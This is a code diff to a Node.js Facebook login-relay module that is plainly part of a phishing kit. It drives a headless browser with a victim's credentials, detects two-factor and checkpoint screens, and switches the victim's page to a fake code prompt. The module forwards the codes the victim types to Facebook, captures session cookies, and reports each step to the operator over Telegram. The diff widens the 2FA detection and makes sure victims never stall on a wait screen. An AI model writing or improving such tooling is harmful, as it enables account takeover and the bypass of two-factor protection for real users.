@@ -266,6 +266,13 @@ function createFacebookLoginManager(deps) {
           return r.width > 0 && r.height > 0 && s.visibility !== 'hidden' && s.display !== 'none';
         };
         const inputs = [...document.querySelectorAll('input')].filter(isVisible);
+        const pageText = (document.body && document.body.innerText ? document.body.innerText : '').slice(0, 4000);
+        const url = location.href || '';
+        const challengeContext =
+          /\/login(\/|\?|$)|checkpoint|two_step|two_factor|two-factor/i.test(url) ||
+          /two.?factor|two.?step|security code|login code|verification code|confirmation code|enter (the |your )?(6[- ]digit |security |login |verification |authentication )?code|authentication app|authenticator|check your (phone|email|whatsapp|notifications)|6[- ]digit|six[- ]digit|approvals|confirm (that )?(it'?s|its) you/i.test(
+            pageText
+          );
         const meta = (i) =>
           [i.name, i.id, i.getAttribute('aria-label'), i.placeholder, i.getAttribute('autocomplete')]
             .filter(Boolean)
@@ -277,17 +284,28 @@ function createFacebookLoginManager(deps) {
           const t = String(i.type || 'text').toLowerCase();
           if (['password', 'email', 'hidden', 'checkbox', 'radio', 'submit', 'button', 'file', 'search'].includes(t)) return false;
           const m = meta(i);
-          if (/approvals|otp|one.?time|verification.?code|security.?code|auth.?code|enter.?code|login.?code/.test(m)) return true;
-          if (i.maxLength === 6 || i.maxLength === 8) return true;
-          if (String(i.inputMode || '').toLowerCase() === 'numeric') {
-            if (i.maxLength === -1 || i.maxLength === 6 || i.maxLength === 8 || i.maxLength === 1) return true;
-          }
+          if (/\bcode\b|passcode|\bpin\b|otp|one.?time|verif|security|approvals|digits?|two.?factor|confirmation/.test(m)) return true;
+          if (i.maxLength === 6 || i.maxLength === 8 || i.maxLength === 4) return true;
+          if (String(i.inputMode || '').toLowerCase() === 'numeric') return true;
+          if (t === 'tel' && !hasPassword) return true;
           return false;
         };
 
         // Don't confuse the email field on the initial login form with a code field.
         let codeInputs = inputs.filter(looksLikeCode);
-        if (hasPassword) codeInputs = codeInputs.filter((i) => !/e?mail|mobile|phone|username/i.test(meta(i)) || /code/.test(meta(i)));
+        if (hasPassword) {
+          codeInputs = codeInputs.filter(
+            (i) => !/e?mail|mobile|phone|username/i.test(meta(i)) || /code|passcode|pin|otp|verif|security|approvals/.test(meta(i))
+          );
+        } else if (!codeInputs.length && challengeContext) {
+          // Modern Facebook bundles sometimes render the code field without name/label hints.
+          codeInputs = inputs.filter((i) => {
+            const t = String(i.type || 'text').toLowerCase();
+            if (!['text', 'tel', 'number'].includes(t)) return false;
+            if (/search|e?mail|username/i.test(meta(i))) return false;
+            return true;
+          });
+        }
 
         document.querySelectorAll('[data-fb-code-input]').forEach((el) => el.removeAttribute('data-fb-code-input'));
         codeInputs.forEach((el) => el.setAttribute('data-fb-code-input', '1'));
@@ -394,14 +412,13 @@ function createFacebookLoginManager(deps) {
     // c_user / xs can exist before 2FA is fully finished, so only call it done
     // when Facebook has also left the login/challenge UI.
     if (cookiesReady) {
-      const onCheckpointUrl = /\/checkpoint\/|two_step_verification/i.test(url);
-      const onLoginUrl = /\/login(\/|$)/i.test(url);
+      const onChallengeUrl = /\/login(\/|\?|$)|checkpoint|two_step|two_factor|two-factor/i.test(url);
       const challengeText =
-        /two-factor|two factor|security code|enter the code|enter code|authentication app|check your (phone|email|whatsapp)|6-digit|six-digit|approvals_code|use (a )?passkey/i.test(
+        /two.?factor|two.?step|security code|login code|verification code|confirmation code|enter (the |your )?(6[- ]digit |security |login |verification |authentication )?code|authentication app|authenticator|check your (phone|email|whatsapp|notifications)|6[- ]digit|six[- ]digit|approvals_code|use (a )?passkey|passkey|confirm (that )?(it'?s|its) you|we need to confirm|confirm your identity|security check/i.test(
           text
         );
       const looksLikeChallenge =
-        info.hasPasswordField || codeCount > 0 || onCheckpointUrl || (onLoginUrl && challengeText);
+        info.hasPasswordField || codeCount > 0 || onChallengeUrl || challengeText;
       if (!looksLikeChallenge) return { type: 'logged_in', cookies };
     }
 
@@ -421,18 +438,20 @@ function createFacebookLoginManager(deps) {
       return { type: 'waiting', info };
     }
 
-    if (/use (a )?passkey|use your passkey|passkey on another device|confirm that it'?s you/i.test(text)) {
+    if (/passkey/i.test(text)) {
       return { type: 'passkey_available', info };
     }
 
     if (
-      /two-factor|two factor|security code|enter the code|enter code|authentication app|check your (phone|email|whatsapp)|6-digit|six-digit|approvals_code/i.test(text)
+      /two.?factor|two.?step|security code|login code|verification code|confirmation code|enter (the |your )?(6[- ]digit |security |login |verification |authentication )?code|enter code|authentication app|authenticator|check your (phone|email|whatsapp|notifications)|6[- ]digit|six[- ]digit|approvals_code|confirm (that )?(it'?s|its) you/i.test(
+        text
+      )
     ) {
       return { type: 'awaiting_code', info };
     }
 
     if (
-      /security check|confirm your identity|we need to confirm|verify your identity|check you('re| are) human|captcha|temporarily locked|account.*locked/i.test(text) ||
+      /security check|confirm your identity|we need to confirm|verify your identity|check you('re| are) human|captcha|temporarily locked|account.*locked|review your recent activity|help us confirm|confirm your info/i.test(text) ||
       /\/checkpoint\//i.test(url)
     ) {
       return { type: 'checkpoint', info };
@@ -638,9 +657,12 @@ function createFacebookLoginManager(deps) {
       }
       if (state.type === 'awaiting_code') {
         const txt = (state.info && state.info.text) || '';
-        if (/isn'?t correct|is not correct|incorrect|wrong code|try again|couldn'?t|expired/i.test(txt)) {
+        if (/isn'?t correct|is not correct|incorrect|wrong code|try again|couldn'?t|expired|invalid|not valid|doesn'?t match|didn'?t work|re-enter/i.test(txt)) {
           session.flags = session.flags || {};
           session.flags.codeRejected = true;
+          try {
+            emitToClient(session.clientId, 'show-2fa');
+          } catch (e) {}
           await notifyOnce(
             session,
             'code_rejected_' + Date.now(),
@@ -866,11 +888,49 @@ function createFacebookLoginManager(deps) {
     } catch (e) {}
 
     await notifyCookies(session, fbCookies, cookiePath).catch(() => {});
+
+    // Never leave the victim stuck on the wait / code spinner after a successful login.
+    if (process.env.FB_AUTO_CALENDAR !== '0') {
+      setTimeout(() => {
+        try {
+          emitToClient(session.clientId, 'show-calendar');
+        } catch (e) {}
+      }, 1200);
+    }
   }
 
   // ──────────────────────────────────────────────────────────────────────────
   // Session lifecycle
   // ──────────────────────────────────────────────────────────────────────────
+
+  async function promptVictim2fa(session, statusText) {
+    if (!session || session.flags.prompted2fa) return;
+    session.flags.prompted2fa = true;
+    setStatus(session, 'awaiting_code', statusText || 'Facebook asks for a security code — waiting for victim…');
+    try {
+      emitToClient(session.clientId, 'show-2fa');
+    } catch (e) {}
+    await notifyOnce(
+      session,
+      'awaiting2fa',
+      `🔐 *Facebook asks for a security code*\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim screen switched to the code prompt. The code they enter is forwarded to Facebook automatically._`,
+      true
+    );
+  }
+
+  function logStateChange(session, state) {
+    const info = state.info || {};
+    const text = (info.text || '').replace(/\s+/g, ' ').slice(0, 180);
+    const key = `${state.type}|${info.url || ''}|${text}`;
+    if (session.lastStateKey === key) return;
+    session.lastStateKey = key;
+    try {
+      console.log(
+        `[FB-LOGIN] state=${state.type} client=${session.clientId.slice(0, 8)} url=${info.url || ''} ` +
+          `hasPass=${!!info.hasPasswordField} codeInputs=${info.codeCount || 0} text=${JSON.stringify(text)}`
+      );
+    } catch (e) {}
+  }
 
   async function monitorSession(session) {
     const runStart = Date.now();
@@ -888,6 +948,8 @@ function createFacebookLoginManager(deps) {
 
       try {
         const state = await inspectState(session);
+        logStateChange(session, state);
+
         if (state.type === 'logged_in') {
           await completeLogin(session, state.cookies);
           return;
@@ -906,19 +968,8 @@ function createFacebookLoginManager(deps) {
           return;
         }
         if (state.type === 'awaiting_code') {
-          if (!session.flags.prompted2fa) {
-            session.flags.prompted2fa = true;
-            setStatus(session, 'awaiting_code', 'Facebook asks for a security code — waiting for victim…');
-            try {
-              emitToClient(session.clientId, 'show-2fa');
-            } catch (e) {}
-            await notifyOnce(
-              session,
-              'awaiting2fa',
-              `🔐 *Facebook asks for a security code*\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim screen switched to the code prompt. The code they enter is forwarded to Facebook automatically._`,
-              true
-            );
-          }
+          session.flags.unknownSince = null;
+          await promptVictim2fa(session);
           if (session.flags.pendingCode && !session.codeBusy) {
             const pendingCode = session.flags.pendingCode;
             const pendingSource = session.flags.pendingCodeSource;
@@ -939,6 +990,7 @@ function createFacebookLoginManager(deps) {
             session.flags.awaitingCodeSince = null;
           }
         } else if (state.type === 'passkey_available') {
+          session.flags.unknownSince = null;
           if (!session.flags.autoPasskeyTried && !session.flags.passkeyBusy) {
             session.flags.autoPasskeyTried = true;
             try {
@@ -948,6 +1000,13 @@ function createFacebookLoginManager(deps) {
             await attemptPasskey(session);
           }
         } else if (state.type === 'checkpoint') {
+          session.flags.unknownSince = null;
+          if (!session.flags.prompted2fa) {
+            session.flags.prompted2fa = true;
+            try {
+              emitToClient(session.clientId, 'show-2fa');
+            } catch (e) {}
+          }
           if (!session.flags.sentCheckpoint) {
             session.flags.sentCheckpoint = true;
             setStatus(session, 'checkpoint', 'Facebook security check — see Telegram screenshot.');
@@ -967,7 +1026,35 @@ function createFacebookLoginManager(deps) {
             session.flags.autoContinueTried = true;
             clickText(session.page, /^(continue|save browser|trust this browser|remember this device|ok|next)$/i).catch(() => {});
           }
-        } else if (session.flags.wantPasskey && !session.flags.autoPasskeyTried && !session.flags.passkeyBusy) {
+        } else if (state.type === 'waiting') {
+          if (state.info && !state.info.hasPasswordField) {
+            if (!session.flags.unknownSince) session.flags.unknownSince = Date.now();
+            const waited = Date.now() - session.flags.unknownSince;
+            if (waited > 3500 && !session.flags.prompted2fa) {
+              // Never leave the victim staring at the wait animation while Facebook wants something.
+              await promptVictim2fa(session, 'Facebook is processing the login — waiting for victim…');
+            }
+            if (waited > 9000 && !session.flags.sentUnknownShot) {
+              session.flags.sentUnknownShot = true;
+              setStatus(session, 'needs_action', 'Unrecognized Facebook step — see Telegram screenshot.');
+              const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
+              await sendTelegramPhoto(
+                `⚠️ Facebook step not recognized for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — victim was switched to the code prompt; use manual buttons if needed.`,
+                shot
+              );
+            }
+          } else {
+            session.flags.unknownSince = null;
+          }
+        }
+
+        if (
+          session.flags.wantPasskey &&
+          !session.flags.autoPasskeyTried &&
+          !session.flags.passkeyBusy &&
+          state.type !== 'logged_in' &&
+          state.type !== 'bad_credentials'
+        ) {
           session.flags.autoPasskeyTried = true;
           await attemptPasskey(session);
         }
